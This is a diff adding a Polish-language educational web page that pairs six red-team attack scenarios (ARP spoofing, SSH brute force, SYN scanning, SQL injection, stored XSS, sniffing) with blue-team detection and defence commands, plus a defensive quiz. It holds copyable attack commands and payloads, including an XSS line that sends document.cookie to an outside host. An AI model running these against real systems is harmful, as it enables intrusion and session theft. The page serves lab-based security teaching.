@@ -1,0 +1,487 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Red Team vs Blue Team – Matryca Ataku i Obrony (CyberLab)</title>
+<meta name="description" content="Interaktywna matryca ataku i obrony: 6 scenariuszy Red Team z komendami laboratoryjnymi oraz odpowiadające im kroki wykrywania i blokowania Blue Team, plus mini-quiz.">
+<meta name="theme-color" content="#0d1117">
+<style>
+:root{
+  --bg:#0d1117;--panel:#151b24;--panel2:#1b2330;--line:#27313f;
+  --text:#e6edf3;--muted:#8b98a9;--accent:#f5a524;--ink:#1a1204;
+  --red:#ff5a5a;--red-bg:rgba(255,90,90,.08);--red-line:#5a2a2a;
+  --blue:#4aa3ff;--blue-bg:rgba(74,163,255,.08);--blue-line:#223a55;
+  --ok:#3fb68b;--err:#ff6b6b;
+  --mono:ui-monospace,"SF Mono","Cascadia Mono",Consolas,"Liberation Mono",monospace;
+  --sans:system-ui,-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;
+}
+*{box-sizing:border-box}
+html{scroll-padding-top:env(safe-area-inset-top,0px)}
+body{margin:0;background:var(--bg);color:var(--text);font-family:var(--sans);line-height:1.55;
+  padding:env(safe-area-inset-top,0px) 0 env(safe-area-inset-bottom,0px)}
+.wrap{max-width:1080px;margin:0 auto;padding:28px 18px 40px}
+h1{font-size:clamp(1.5rem,5vw,2.2rem);line-height:1.15;margin:0 0 8px;letter-spacing:-.02em}
+h1 span.r{color:var(--red)}h1 span.b{color:var(--blue)}
+h2{font-size:1.1rem;margin:0 0 14px}
+.lead{margin:0;color:var(--muted);max-width:68ch}
+:focus-visible{outline:2px solid var(--accent);outline-offset:2px}
+.panel{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:20px;margin-top:22px}
+
+.banner{margin-top:20px;border-left:3px solid var(--accent);background:var(--panel);border-radius:10px;padding:14px 16px}
+.banner p{margin:0;font-size:.9rem;color:#f0d9a8}
+.banner b{color:#fff}
+
+.scn-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(230px,1fr));gap:10px}
+.scn{text-align:left;background:var(--panel2);color:var(--text);border:1px solid var(--line);border-radius:10px;
+  padding:14px;cursor:pointer;font:inherit;min-height:60px}
+.scn:hover{border-color:var(--muted)}
+.scn[aria-pressed="true"]{border-color:var(--accent);box-shadow:inset 0 0 0 1px var(--accent)}
+.scn b{display:block;font-size:.92rem;margin-bottom:3px}
+.scn span{font-size:.78rem;color:var(--muted)}
+
+.targets{display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:14px;margin-top:18px}
+label.l{display:block;font-size:.85rem;color:var(--muted);margin-bottom:6px}
+input[type=text]{width:100%;background:var(--bg);color:var(--text);border:1px solid var(--line);
+  border-radius:8px;padding:12px 14px;font:600 1rem var(--mono);min-height:48px}
+.err{display:none;margin-top:8px;padding:9px 12px;border-left:3px solid var(--err);background:rgba(255,107,107,.08);
+  color:#ffb3b3;border-radius:6px;font-size:.85rem}
+.err.show{display:block}
+
+.split{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:22px}
+.side{border-radius:12px;padding:18px;border:1px solid}
+.side.red{background:var(--red-bg);border-color:var(--red-line)}
+.side.blue{background:var(--blue-bg);border-color:var(--blue-line)}
+.side h3{margin:0 0 4px;font-size:1.05rem}
+.side.red h3{color:var(--red)}
+.side.blue h3{color:var(--blue)}
+.side .role{font-size:.72rem;text-transform:uppercase;letter-spacing:.06em;color:var(--muted);margin:0 0 10px}
+.side p.desc{margin:0 0 14px;font-size:.9rem;color:#dbe2ea}
+.sub{font-size:.8rem;color:var(--muted);margin:14px 0 6px;font-weight:700;text-transform:uppercase;letter-spacing:.04em}
+.cmdbox{display:flex;gap:8px;margin-top:8px;align-items:stretch}
+pre{flex:1;min-width:0;margin:0;background:var(--bg);border:1px solid var(--line);border-radius:8px;padding:12px;
+  font:600 .85rem/1.45 var(--mono);overflow-x:auto;white-space:pre}
+.copy{min-height:44px;border-radius:8px;border:1px solid var(--line);background:var(--panel2);color:var(--text);
+  cursor:pointer;font:600 .8rem var(--sans);padding:0 12px;white-space:nowrap}
+.copy:hover{border-color:var(--muted)}
+.copy.copied{border-color:var(--ok);color:var(--ok)}
+.placeholder{text-align:center;color:var(--muted);padding:30px 10px;font-size:.92rem}
+
+.q-wrap{margin-top:16px}
+.q-start{display:flex;gap:10px;flex-wrap:wrap;align-items:center}
+.btn{min-height:48px;border-radius:8px;border:1px solid var(--accent);background:var(--accent);color:var(--ink);
+  cursor:pointer;font:700 .92rem var(--sans);padding:0 18px}
+.btn:hover{filter:brightness(1.1)}
+.btn.ghost{background:transparent;color:var(--text);border-color:var(--line)}
+.btn:disabled{opacity:.4;cursor:not-allowed;filter:none}
+.qcard{margin-top:18px;background:var(--panel2);border:1px solid var(--line);border-radius:10px;padding:18px}
+.qprog{font-size:.78rem;color:var(--muted);margin-bottom:10px}
+.qlog{background:var(--bg);border:1px solid var(--line);border-left:3px solid var(--blue);border-radius:6px;
+  padding:12px 14px;font:.82rem/1.5 var(--mono);white-space:pre-wrap;word-break:break-word;color:#c3cdd9;margin-bottom:14px}
+.qtext{font-weight:600;margin:0 0 12px}
+.opts{display:flex;flex-direction:column;gap:8px}
+.opt{text-align:left;background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:11px 14px;
+  cursor:pointer;font:600 .88rem var(--mono);color:var(--text)}
+.opt:hover{border-color:var(--muted)}
+.opt.ok{border-color:var(--ok);background:rgba(63,182,139,.1);color:var(--ok)}
+.opt.bad{border-color:var(--err);background:rgba(255,107,107,.1);color:var(--err)}
+.opt:disabled{cursor:default}
+.explain{margin-top:12px;font-size:.86rem;color:#c3cdd9;display:none}
+.explain.show{display:block}
+.qfoot{display:flex;gap:10px;margin-top:14px}
+.score{font-size:1.1rem;font-weight:700;margin-top:10px}
+
+footer{margin-top:26px;border-left:3px solid var(--accent);background:var(--panel);border-radius:12px;padding:18px 20px}
+footer p{margin:0 0 14px;max-width:72ch;font-size:.92rem;color:#c3cdd9}
+.back{display:inline-block;text-decoration:none;background:var(--accent);color:var(--ink);font-weight:700;
+  padding:13px 20px;border-radius:8px;min-height:46px}
+@media(max-width:760px){.split{grid-template-columns:1fr}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <h1><span class="r">Red</span> Team vs <span class="b">Blue</span> Team: matryca ataku i obrony</h1>
+    <p class="lead">Wybierz scenariusz, zobacz jak wygląda atak od strony Red Team oraz jak wykryć go i zablokować od strony Blue Team. Wszystko działa lokalnie w przeglądarce.</p>
+  </header>
+
+  <div class="banner">
+    <p><b>Wyłącznie do własnego laboratorium.</b> Poniższe komendy uruchamiaj tylko w izolowanym środowisku testowym (np. maszyny wirtualne VirtualBox w sieci NAT/host-only), na systemach, które sam skonfigurowałeś do nauki.</p>
+  </div>
+
+  <section class="panel" aria-labelledby="h-scn">
+    <h2 id="h-scn">1. Wybierz scenariusz ataku</h2>
+    <div class="scn-grid" id="scnGrid" role="group" aria-label="Scenariusz ataku"></div>
+
+    <div class="targets">
+      <div>
+        <label class="l" for="target">Adres IP celu (laboratorium)</label>
+        <input type="text" id="target" value="192.168.56.102" autocomplete="off" spellcheck="false">
+      </div>
+      <div id="gwBox" hidden>
+        <label class="l" for="gateway">Adres IP bramy (gateway)</label>
+        <input type="text" id="gateway" value="192.168.56.1" autocomplete="off" spellcheck="false">
+      </div>
+    </div>
+    <div class="err" id="ipErr" role="alert"></div>
+  </section>
+
+  <section id="splitSection" hidden>
+    <div class="split">
+      <div class="side red">
+        <p class="role">Red Team · Audyt</p>
+        <h3 id="redTitle"></h3>
+        <p class="desc" id="redDesc"></p>
+        <div id="redCmds"></div>
+      </div>
+      <div class="side blue">
+        <p class="role">Blue Team · Obrona</p>
+        <h3 id="blueTitle"></h3>
+        <p class="sub" style="margin-top:0">Wykrywanie</p>
+        <p class="desc" id="blueDetectDesc"></p>
+        <div id="blueDetectCmds"></div>
+        <p class="sub">Blokowanie / mitygacja</p>
+        <p class="desc" id="blueDefenseDesc"></p>
+        <div id="blueDefenseCmds"></div>
+      </div>
+    </div>
+  </section>
+
+  <section class="panel" id="noScn">
+    <p class="placeholder">Wybierz scenariusz powyżej, aby zobaczyć panele Red Team i Blue Team.</p>
+  </section>
+
+  <section class="panel q-wrap" aria-labelledby="h-quiz">
+    <h2 id="h-quiz">2. Mini-quiz: Zostań Blue Teamem</h2>
+    <p class="desc" style="margin:0 0 4px;color:var(--muted)">5 pytań: zobaczysz fragment logu lub objaw ataku i wybierzesz właściwą reakcję obronną.</p>
+    <div class="q-start">
+      <button class="btn" id="qStart" type="button">Rozpocznij quiz</button>
+    </div>
+    <div id="qArea"></div>
+  </section>
+
+  <footer>
+    <p><strong>Informacja edukacyjna.</strong> To narzędzie tylko wyświetla i generuje tekst — niczego nie uruchamia ani nie wysyła. Komendy Red Team wolno uruchamiać wyłącznie we własnym, odizolowanym laboratorium (np. maszyny wirtualne VirtualBox w sieci NAT/host-only) na systemach i kontach utworzonych do nauki. Używanie ich wobec cudzej infrastruktury bez wyraźnej, pisemnej zgody właściciela jest nielegalne.</p>
+    <a class="back" href="https://blogspot.com" rel="noopener">← Wróć na mojego bloga</a>
+  </footer>
+</div>
+
+<script>
+(function(){
+  var $ = function(id){ return document.getElementById(id); };
+
+  var SCN = [
+    {
+      id: 'arp', name: 'ARP Spoofing / Man-in-the-Middle (LAN)', tag: 'Warstwa 2 · LAN', needsGw: true,
+      red: {
+        desc: 'Atakujący wysyła sfałszowane komunikaty ARP, podszywając się pod bramę (lub ofiarę), dzięki czemu urządzenia w sieci LAN zaczynają kierować ruch przez jego maszynę. Pozwala to przechwytywać i modyfikować pakiety (Man-in-the-Middle).',
+        cmds: [
+          'arpspoof -i eth0 -t {target} {gateway}',
+          'arpspoof -i eth0 -t {gateway} {target}',
+          'echo 1 > /proc/sys/net/ipv4/ip_forward'
+        ]
+      },
+      blue: {
+        detectDesc: 'Szukaj dwóch różnych adresów IP wskazujących na ten sam adres MAC albo nagłej zmiany MAC przypisanego do bramy.',
+        detectCmds: [
+          'arp -a',
+          'sudo arpwatch -i eth0',
+          'tshark -Y "arp.duplicate-address-frame" -i eth0'
+        ],
+        defenseDesc: 'Na przełączniku zarządzalnym włącz Dynamic ARP Inspection (DAI) wraz z DHCP snooping, a dla kluczowych hostów ustaw statyczny wpis ARP.',
+        defenseCmds: [
+          'ip dhcp snooping\nip arp inspection vlan 10',
+          'arp -s {gateway} aa:bb:cc:dd:ee:ff'
+        ]
+      }
+    },
+    {
+      id: 'brute', name: 'Brute Force / Atak słownikowy na SSH', tag: 'Zdalny dostęp', needsGw: false,
+      red: {
+        desc: 'Automatyczne wypróbowywanie wielu kombinacji loginów i haseł w celu uzyskania dostępu przez SSH, zwykle z użyciem słownika popularnych haseł.',
+        cmds: [
+          'hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://{target} -t 4'
+        ]
+      },
+      blue: {
+        detectDesc: 'Sprawdź logi uwierzytelniania pod kątem powtarzających się nieudanych logowań z jednego adresu IP.',
+        detectCmds: [
+          'journalctl -u ssh -f | grep "Failed password"',
+          'grep "Failed password" /var/log/auth.log | tail -n 20',
+          'lastb | head -n 20'
+        ],
+        defenseDesc: 'Zainstaluj i skonfiguruj fail2ban do automatycznego banowania, ogranicz tempo połączeń na firewallu i wyłącz logowanie hasłem.',
+        defenseCmds: [
+          'sudo apt install fail2ban\n# /etc/fail2ban/jail.local\n[sshd]\nenabled = true\nmaxretry = 4\nbantime = 3600',
+          'sudo fail2ban-client status sshd',
+          'sudo ufw limit 22/tcp',
+          '# /etc/ssh/sshd_config\nPasswordAuthentication no\n\nsudo systemctl restart sshd'
+        ]
+      }
+    },
+    {
+      id: 'nmap', name: 'Rekonesans i skanowanie portów (Nmap SYN Scan)', tag: 'Rekonesans', needsGw: false,
+      red: {
+        desc: 'Skanowanie półotwarte (SYN) pozwala szybko i względnie skrycie wykryć otwarte porty oraz działające usługi celu, bez pełnego nawiązywania połączenia TCP.',
+        cmds: [
+          'nmap -sS -p- -T4 {target}',
+          'sudo nmap -sS -sV -O {target}'
+        ]
+      },
+      blue: {
+        detectDesc: 'Obserwuj ruch pod kątem dużej liczby pakietów SYN bez dokończonego trójstronnego uzgadniania (handshake) z jednego adresu.',
+        detectCmds: [
+          "sudo tcpdump -i eth0 'tcp[13] == 2' and host {target}",
+          "watch -n1 'netstat -ant | grep SYN_RECV | wc -l'",
+          '# Wireshark: filtr tcp.flags.syn==1 and tcp.flags.ack==0'
+        ],
+        defenseDesc: 'Wdróż detekcję skanowania (np. psad) oraz ogranicz tempo nowych połączeń SYN na firewallu.',
+        defenseCmds: [
+          'sudo apt install psad\nsudo psad --fw-analyze',
+          'iptables -A INPUT -p tcp --syn -m limit --limit 1/s --limit-burst 3 -j ACCEPT\niptables -A INPUT -p tcp --syn -j DROP'
+        ]
+      }
+    },
+    {
+      id: 'sqli', name: 'SQL Injection (Wstrzykiwanie zapytań SQL)', tag: 'Aplikacje webowe', needsGw: false,
+      red: {
+        desc: 'Wstrzyknięcie fragmentu zapytania SQL do pola formularza lub parametru URL pozwala obejść logowanie albo odczytać/zmodyfikować dane w bazie.',
+        cmds: [
+          "' OR '1'='1' -- -",
+          'sqlmap -u "http://{target}/login.php?id=1" --batch --dbs'
+        ]
+      },
+      blue: {
+        detectDesc: 'Przeszukaj logi serwera WWW pod kątem typowych fragmentów składni SQL w parametrach żądań.',
+        detectCmds: [
+          'grep -iE "union select|or 1=1|information_schema" /var/log/apache2/access.log',
+          'tail -f /var/log/modsec_audit.log'
+        ],
+        defenseDesc: 'Stosuj wyłącznie zapytania parametryzowane (prepared statements), nadawaj kontu bazodanowemu minimalne uprawnienia i włącz WAF z regułami OWASP CRS.',
+        defenseCmds: [
+          '// PHP + PDO\n$stmt = $pdo->prepare("SELECT * FROM users WHERE id = ?");\n$stmt->execute([$id]);',
+          'sudo a2enmod security2\n# ModSecurity + OWASP Core Rule Set'
+        ]
+      }
+    },
+    {
+      id: 'xss', name: 'Cross-Site Scripting (Stored XSS)', tag: 'Aplikacje webowe', needsGw: false,
+      red: {
+        desc: 'Stored XSS polega na zapisaniu złośliwego skryptu (np. w komentarzu) w bazie danych aplikacji. Skrypt wykonuje się potem w przeglądarce każdego odwiedzającego tę stronę.',
+        cmds: [
+          "<script>fetch('http://{target}:8000/c?'+document.cookie)<" + "/script>",
+          "<script>alert('XSS-test')<" + "/script>"
+        ]
+      },
+      blue: {
+        detectDesc: 'Przeszukaj logi aplikacji i treści przechowywane w bazie pod kątem znaczników skryptowych.',
+        detectCmds: [
+          'grep -i "<script" /var/log/nginx/access.log',
+          "SELECT * FROM comments WHERE content LIKE '%<script%';"
+        ],
+        defenseDesc: 'Koduj dane wyjściowe i sanityzuj wejście, ustaw restrykcyjny Content-Security-Policy oraz flagi HttpOnly i Secure na ciasteczkach sesji.',
+        defenseCmds: [
+          '// wyjście: htmlspecialchars($comment, ENT_QUOTES)\n// lub biblioteka DOMPurify po stronie klienta',
+          "Content-Security-Policy: default-src 'self'",
+          'Set-Cookie: session=...; HttpOnly; Secure; SameSite=Strict'
+        ]
+      }
+    },
+    {
+      id: 'sniff', name: 'Przechwytywanie nieszyfrowanego ruchu HTTP (Sniffing)', tag: 'Warstwa sieci', needsGw: false,
+      red: {
+        desc: 'Jeśli atakujący znajduje się w tym samym segmencie sieci (np. po ARP spoofingu), może przechwycić i odczytać ruch HTTP przesyłany jawnym tekstem, w tym loginy i hasła.',
+        cmds: [
+          "sudo tcpdump -i eth0 -A 'tcp port 80 and host {target}'",
+          '# Wireshark: filtr http.request.method == "POST"'
+        ]
+      },
+      blue: {
+        detectDesc: 'Analizuj przechwycony ruch pod kątem danych uwierzytelniających przesyłanych jawnym tekstem oraz monitoruj sieć systemem IDS/IPS.',
+        detectCmds: [
+          '# Wireshark: filtr http contains "password"',
+          'tail -f /var/log/suricata/fast.log'
+        ],
+        defenseDesc: 'Wymuś szyfrowanie całego ruchu WWW, segmentuj sieć i ogranicz możliwość podsłuchu w warstwie 2.',
+        defenseCmds: [
+          '# Nginx: przekierowanie 80 -> 443\nreturn 301 https://$host$request_uri;',
+          'Strict-Transport-Security: max-age=31536000; includeSubDomains',
+          '# Segmentacja: VLAN + uwierzytelnianie portów 802.1X'
+        ]
+      }
+    }
+  ];
+
+  function ipError(v){
+    if (!v) return 'Pole adresu nie może być puste.';
+    var m = v.match(/^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})$/);
+    if (!m) return 'Podaj poprawny adres IPv4, np. 192.168.56.102.';
+    var allOk = m.slice(1).every(function(o){ return +o <= 255; });
+    if (!allOk) return 'Każda część adresu musi mieścić się w zakresie 0–255.';
+    return '';
+  }
+
+  function fill(tpl){
+    var t = $('target').value.trim();
+    var g = $('gateway').value.trim();
+    return tpl.replaceAll('{target}', t || '{target}').replaceAll('{gateway}', g || '{gateway}');
+  }
+
+  function cmdBlock(container, text){
+    var box = document.createElement('div'); box.className = 'cmdbox';
+    var pre = document.createElement('pre'); pre.textContent = text;
+    var btn = document.createElement('button'); btn.type = 'button'; btn.className = 'copy'; btn.textContent = 'Kopiuj';
+    btn.addEventListener('click', function(){
+      function ok(){ btn.textContent = 'Skopiowano'; btn.classList.add('copied'); setTimeout(function(){ btn.textContent = 'Kopiuj'; btn.classList.remove('copied'); }, 1300); }
+      function fb(){
+        var a = document.createElement('textarea'); a.value = text; a.style.position = 'fixed'; a.style.opacity = '0';
+        document.body.appendChild(a); a.select();
+        try { if (document.execCommand('copy')) ok(); } catch (e) {}
+        document.body.removeChild(a);
+      }
+      if (navigator.clipboard && navigator.clipboard.writeText) { navigator.clipboard.writeText(text).then(ok, fb); } else { fb(); }
+    });
+    box.appendChild(pre); box.appendChild(btn); container.appendChild(box);
+  }
+
+  var current = null;
+
+  function renderScenario(){
+    if (!current) return;
+    var ge = $('gwBox'), te = $('target'), ipe = $('ipErr');
+    var errs = [ipError(te.value.trim())];
+    if (current.needsGw) errs.push(ipError($('gateway').value.trim()));
+    var firstErr = errs.filter(Boolean)[0];
+    if (firstErr) { ipe.textContent = firstErr; ipe.classList.add('show'); } else { ipe.classList.remove('show'); }
+
+    $('redTitle').textContent = current.name;
+    $('redDesc').textContent = current.red.desc;
+    var rc = $('redCmds'); rc.innerHTML = '';
+    current.red.cmds.forEach(function(c){ cmdBlock(rc, fill(c)); });
+
+    $('blueTitle').textContent = current.name;
+    $('blueDetectDesc').textContent = current.blue.detectDesc;
+    var dc = $('blueDetectCmds'); dc.innerHTML = '';
+    current.blue.detectCmds.forEach(function(c){ cmdBlock(dc, fill(c)); });
+    $('blueDefenseDesc').textContent = current.blue.defenseDesc;
+    var fc = $('blueDefenseCmds'); fc.innerHTML = '';
+    current.blue.defenseCmds.forEach(function(c){ cmdBlock(fc, fill(c)); });
+
+    ge.hidden = !current.needsGw;
+    $('splitSection').hidden = false;
+    $('noScn').hidden = true;
+  }
+
+  var grid = $('scnGrid');
+  SCN.forEach(function(s){
+    var b = document.createElement('button'); b.type = 'button'; b.className = 'scn'; b.setAttribute('aria-pressed', 'false');
+    var strong = document.createElement('b'); strong.textContent = s.name;
+    var span = document.createElement('span'); span.textContent = s.tag;
+    b.appendChild(strong); b.appendChild(span);
+    b.addEventListener('click', function(){
+      current = s;
+      Array.prototype.forEach.call(grid.children, function(c){ c.setAttribute('aria-pressed', c === b ? 'true' : 'false'); });
+      renderScenario();
+    });
+    grid.appendChild(b);
+  });
+  $('target').addEventListener('input', renderScenario);
+  $('gateway').addEventListener('input', renderScenario);
+
+  /* --- Quiz --- */
+  var QUIZ = [
+    {
+      log: '/var/log/auth.log:\nFailed password for invalid user root from 45.33.12.90 port 51234 ssh2\nFailed password for invalid user root from 45.33.12.90 port 51240 ssh2\nFailed password for invalid user root from 45.33.12.90 port 51247 ssh2\n(...powtarza się kilkadziesiąt razy w ciągu minuty)',
+      q: 'Zauważyłeś powtarzające się nieudane logowania z jednego adresu IP. Jaka komenda sprawdzi, czy automatyczna ochrona już zareagowała?',
+      opts: ['sudo fail2ban-client status sshd', 'sudo rm /var/log/auth.log', 'nmap -sS 45.33.12.90', 'sudo apt upgrade'],
+      correct: 0,
+      explain: 'fail2ban-client status sshd pokazuje aktualnie zbanowane adresy IP w jailu sshd. Jeśli atakujący nie jest jeszcze zbanowany, warto skonfigurować lub dostroić jail (maxretry, bantime).'
+    },
+    {
+      log: '$ arp -a\n? (192.168.1.1) at aa:11:22:33:44:55 [ether] on eth0\n? (192.168.1.1) at bb:66:77:88:99:00 [ether] on eth0   <- zmieniło się po chwili',
+      q: 'Adres MAC przypisany do bramy 192.168.1.1 zmienił się w krótkim czasie. Jaki krok jest właściwą reakcją na tym etapie?',
+      opts: ['Zablokować port 80 regułą ufw', 'Włączyć Dynamic ARP Inspection (DAI) na przełączniku lub dodać statyczny wpis ARP dla bramy', 'Zrestartować serwer DNS', 'Zwiększyć limit wątków w fail2ban'],
+      correct: 1,
+      explain: 'Zmieniający się adres MAC bramy to typowy objaw ARP spoofingu. DAI na przełączniku zarządzalnym (razem z DHCP snooping) odrzuca sfałszowane komunikaty ARP; dla pojedynczego hosta pomaga też statyczny wpis arp -s.'
+    },
+    {
+      log: "access.log:\nGET /products.php?id=1' OR '1'='1' -- - HTTP/1.1\" 200 4521",
+      q: 'W logu serwera WWW widać próbę wstrzyknięcia SQL w parametrze id. Jaka zmiana w kodzie aplikacji trwale eliminuje tę klasę podatności?',
+      opts: ['Zwiększenie limitu czasu zapytań do bazy', 'Zastosowanie zapytań parametryzowanych (prepared statements) zamiast sklejania zapytań SQL', 'Zablokowanie portu 3306 na zaporze', 'Wyłączenie logowania żądań HTTP'],
+      correct: 1,
+      explain: 'Zapytania parametryzowane (prepared statements) oddzielają dane od logiki zapytania, dzięki czemu wprowadzone przez użytkownika znaki specjalne nie zmieniają struktury zapytania SQL.'
+    },
+    {
+      log: "Tabela komentarzy w bazie zawiera wpis:\n<script>document.location='http://evil.example/steal?'+document.cookie<" + "/script>\nSkrypt wykonuje się w przeglądarce każdego użytkownika, który otworzy stronę z komentarzami.",
+      q: 'To przykład przechowanego (Stored) XSS. Które działanie najskuteczniej ogranicza ryzyko takich ataków?',
+      opts: ['Kodowanie danych wyjściowych (output encoding), sanityzacja wejścia i nagłówek Content-Security-Policy', 'Wydłużenie czasu ważności sesji', 'Otwarcie portu 443 na zaporze', 'Włączenie Dynamic ARP Inspection'],
+      correct: 0,
+      explain: 'Kodowanie wyjścia (np. htmlspecialchars) i restrykcyjny Content-Security-Policy uniemożliwiają wykonanie wstrzykniętego skryptu w przeglądarce ofiary, nawet jeśli dane trafiły do bazy.'
+    },
+    {
+      log: 'Przechwycony ruch (tcpdump/Wireshark) pokazuje żądanie:\nPOST /login HTTP/1.1\nusername=admin&password=admin123\n(cały ruch przesyłany portem 80, bez szyfrowania)',
+      q: 'Dane logowania są przesyłane jawnym tekstem przez HTTP. Jakie rozwiązanie trwale usuwa ten problem?',
+      opts: ['Zmienić hasło administratora na dłuższe', 'Wymusić HTTPS (przekierowanie z portu 80 i nagłówek HSTS) oraz segmentację sieci', 'Zablokować port 22 na zaporze', 'Wyłączyć logi serwera WWW'],
+      correct: 1,
+      explain: 'Wymuszenie HTTPS wraz z HSTS szyfruje cały ruch, więc nawet przechwycone pakiety są bezużyteczne dla atakującego. Segmentacja sieci dodatkowo ogranicza, kto w ogóle może podsłuchać ruch w warstwie 2.'
+    }
+  ];
+
+  var qi = 0, score = 0, answered = false;
+
+  function renderQuiz(){
+    var area = $('qArea'); area.innerHTML = '';
+    var card = document.createElement('div'); card.className = 'qcard';
+    var prog = document.createElement('div'); prog.className = 'qprog'; prog.textContent = 'Pytanie ' + (qi + 1) + ' z ' + QUIZ.length;
+    var log = document.createElement('div'); log.className = 'qlog'; log.textContent = QUIZ[qi].log;
+    var qt = document.createElement('p'); qt.className = 'qtext'; qt.textContent = QUIZ[qi].q;
+    var opts = document.createElement('div'); opts.className = 'opts';
+    var explain = document.createElement('div'); explain.className = 'explain'; explain.textContent = QUIZ[qi].explain;
+
+    QUIZ[qi].opts.forEach(function(o, idx){
+      var b = document.createElement('button'); b.type = 'button'; b.className = 'opt'; b.textContent = o;
+      b.addEventListener('click', function(){
+        if (answered) return;
+        answered = true;
+        var correctIdx = QUIZ[qi].correct;
+        Array.prototype.forEach.call(opts.children, function(c, ci){
+          c.disabled = true;
+          if (ci === correctIdx) c.classList.add('ok');
+          else if (ci === idx) c.classList.add('bad');
+        });
+        if (idx === correctIdx) score++;
+        explain.classList.add('show');
+        next.disabled = false;
+      });
+      opts.appendChild(b);
+    });
+
+    var qfoot = document.createElement('div'); qfoot.className = 'qfoot';
+    var next = document.createElement('button'); next.type = 'button'; next.className = 'btn'; next.disabled = true;
+    next.textContent = qi < QUIZ.length - 1 ? 'Następne pytanie' : 'Zobacz wynik';
+    next.addEventListener('click', function(){
+      if (qi < QUIZ.length - 1) { qi++; answered = false; renderQuiz(); } else { renderScore(); }
+    });
+    qfoot.appendChild(next);
+
+    card.appendChild(prog); card.appendChild(log); card.appendChild(qt); card.appendChild(opts); card.appendChild(explain); card.appendChild(qfoot);
+    area.appendChild(card);
+  }
+
+  function renderScore(){
+    var area = $('qArea'); area.innerHTML = '';
+    var card = document.createElement('div'); card.className = 'qcard';
+    var s = document.createElement('div'); s.className = 'score';
+    s.textContent = 'Wynik: ' + score + ' / ' + QUIZ.length + ' — ' + (score === QUIZ.length ? 'pełna zgodność, gotowy Blue Team!' : score >= 3 ? 'solidny wynik, warto przejrzeć pominięte tematy.' : 'warto wrócić do scenariuszy powyżej i powtórzyć materiał.');
+    var again = document.createElement('button'); again.type = 'button'; again.className = 'btn'; again.style.marginTop = '14px';
+    again.textContent = 'Spróbuj ponownie';
+    again.addEventListener('click', function(){ qi = 0; score = 0; answered = false; renderQuiz(); });
+    card.appendChild(s); card.appendChild(again);
+    area.appendChild(card);
+  }
+
+  $('qStart').addEventListener('click', function(){ qi = 0; score = 0; answered = false; renderQuiz(); });
+})();
+</script>
+</body>
+</html>
